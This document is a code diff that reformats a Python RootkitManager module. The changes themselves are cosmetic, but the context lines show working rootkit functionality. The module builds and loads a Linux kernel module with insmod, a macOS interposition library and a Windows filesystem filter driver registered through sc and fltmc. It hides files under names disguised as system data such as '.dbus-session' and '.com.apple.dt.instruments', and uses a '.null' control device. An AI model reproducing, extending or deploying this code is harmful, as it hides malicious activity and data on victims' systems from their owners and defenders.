@@ -22,6 +22,7 @@ Usage::
     # ... later ...
     mgr.uninstall()
 """
+
 from __future__ import annotations
 
 import logging
@@ -29,7 +30,6 @@ import os
 import platform
 import shutil
 import subprocess
-import sys
 from pathlib import Path
 from typing import Any
 
@@ -105,10 +105,9 @@ class RootkitManager:
             return False
 
         # Compile if source is available
-        if self._auto_compile:
-            if not self._compile():
-                logger.debug("Rootkit: native module compilation failed")
-                return False
+        if self._auto_compile and not self._compile():
+            logger.debug("Rootkit: native module compilation failed")
+            return False
 
         # Load the module
         if not self._load():
@@ -166,10 +165,10 @@ class RootkitManager:
         # Hide default data file prefixes
         default_prefixes = [
             ".com.apple.dt.instruments",  # stealth data dir (macOS)
-            ".dbus-session",              # stealth data dir (Linux)
-            "preferences.db",             # stealth db name
+            ".dbus-session",  # stealth data dir (Linux)
+            "preferences.db",  # stealth db name
             "cache.db",
-            ".null",                      # our control device
+            ".null",  # our control device
         ]
         for prefix in default_prefixes:
             if self._bridge.hide_file_prefix(prefix):
@@ -203,6 +202,7 @@ class RootkitManager:
         if _get_platform() == "windows":
             try:
                 import ctypes
+
                 return ctypes.windll.shell32.IsUserAnAdmin() != 0  # type: ignore
             except Exception:
                 return False
@@ -243,7 +243,9 @@ class RootkitManager:
         try:
             result = subprocess.run(
                 ["make", "-C", str(native_dir)],
-                capture_output=True, text=True, timeout=120,
+                capture_output=True,
+                text=True,
+                timeout=120,
             )
             if result.returncode == 0:
                 return (native_dir / "hidemod.ko").exists()
@@ -263,7 +265,9 @@ class RootkitManager:
         try:
             result = subprocess.run(
                 ["make", "-C", str(native_dir)],
-                capture_output=True, text=True, timeout=30,
+                capture_output=True,
+                text=True,
+                timeout=30,
             )
             if result.returncode == 0:
                 return (native_dir / "interpose.dylib").exists()
@@ -294,7 +298,9 @@ class RootkitManager:
         try:
             result = subprocess.run(
                 ["insmod", str(ko_path)],
-                capture_output=True, text=True, timeout=10,
+                capture_output=True,
+                text=True,
+                timeout=10,
             )
             return result.returncode == 0
         except Exception:
@@ -321,9 +327,10 @@ class RootkitManager:
         try:
             # Register the driver (quote binPath for paths with spaces)
             sc_result = subprocess.run(
-                ["sc", "create", "HideFilter", "type=filesys",
-                 f'binPath="{sys_path}"'],
-                capture_output=True, text=True, timeout=10,
+                ["sc", "create", "HideFilter", "type=filesys", f'binPath="{sys_path}"'],
+                capture_output=True,
+                text=True,
+                timeout=10,
             )
             if sc_result.returncode != 0:
                 logger.debug(
@@ -335,7 +342,9 @@ class RootkitManager:
             # Load via fltmc
             result = subprocess.run(
                 ["fltmc", "load", "HideFilter"],
-                capture_output=True, text=True, timeout=10,
+                capture_output=True,
+                text=True,
+                timeout=10,
             )
             return result.returncode == 0
         except Exception:
@@ -357,7 +366,9 @@ class RootkitManager:
         try:
             result = subprocess.run(
                 ["rmmod", "hidemod"],
-                capture_output=True, text=True, timeout=10,
+                capture_output=True,
+                text=True,
+                timeout=10,
             )
             return result.returncode == 0
         except Exception:
@@ -368,7 +379,9 @@ class RootkitManager:
         try:
             flt_result = subprocess.run(
                 ["fltmc", "unload", "HideFilter"],
-                capture_output=True, text=True, timeout=10,
+                capture_output=True,
+                text=True,
+                timeout=10,
             )
             if flt_result.returncode != 0:
                 logger.debug(
@@ -380,7 +393,9 @@ class RootkitManager:
 
             sc_result = subprocess.run(
                 ["sc", "delete", "HideFilter"],
-                capture_output=True, text=True, timeout=10,
+                capture_output=True,
+                text=True,
+                timeout=10,
             )
             if sc_result.returncode != 0:
                 logger.debug(
